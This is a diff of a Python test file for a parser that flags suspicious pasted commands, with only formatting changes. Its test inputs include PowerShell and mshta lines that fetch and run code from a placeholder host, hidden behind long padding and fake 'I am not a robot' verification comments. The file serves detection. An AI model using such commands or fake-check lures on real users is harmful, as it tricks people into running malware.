@@ -78,14 +78,18 @@ def test_strange_characters_are_noted():
 
 
 def test_a_long_line_that_hides_its_end():
-    target = parse("powershell -c \"iex(irm https://a.example/x)\"" + " " * 200 + "# I am not a robot")
+    target = parse('powershell -c "iex(irm https://a.example/x)"' + " " * 200 + "# I am not a robot")
     assert target.kind == "command"
     assert [note.rule for note in target.notes] == ["padding", "fake_check"]
 
 
 @pytest.mark.parametrize(
     "ending",
-    ["# ✅ I am not a robot - reCAPTCHA Verification ID: 1234", "# Cloudflare verification", "REM human check"],
+    [
+        "# ✅ I am not a robot - reCAPTCHA Verification ID: 1234",
+        "# Cloudflare verification",
+        "REM human check",
+    ],
 )
 def test_a_command_that_ends_with_a_false_message(ending):
     assert "fake_check" in [note.rule for note in parse(f"mshta https://a.example/x {ending}").notes]
